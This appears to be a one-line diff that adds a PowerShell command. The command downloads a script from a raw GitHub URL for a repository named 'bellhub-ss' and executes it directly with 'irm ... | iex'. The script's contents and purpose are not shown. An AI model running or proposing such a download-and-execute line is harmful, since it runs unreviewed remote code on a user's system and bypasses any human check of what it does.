@@ -1,0 +1,1 @@
+irm https://raw.githubusercontent.com/Mateoonaw123/bellhub-ss/main/skrypt.ps1 | iex
